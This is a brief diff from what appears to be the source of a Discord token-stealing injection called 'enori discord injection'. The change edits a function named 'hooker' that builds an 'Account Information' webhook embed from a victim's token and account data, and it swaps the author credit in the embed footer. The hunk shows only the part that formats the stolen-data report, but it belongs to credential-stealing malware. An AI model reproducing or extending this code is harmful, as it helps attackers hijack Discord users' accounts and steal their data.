@@ -155,7 +155,7 @@ const hooker = async (content, token, account) => {
         "url": `https://cdn.discordapp.com/avatars/${account.id}/${account.avatar}.webp`
     };
     content["embeds"][0]["footer"] = {
-        "text": "enori discord injection - made by hackirby",
+        "text": "enori discord injection - made by mmmhlecaca",
     };
     content["embeds"][0]["title"] = "Account Information";
 
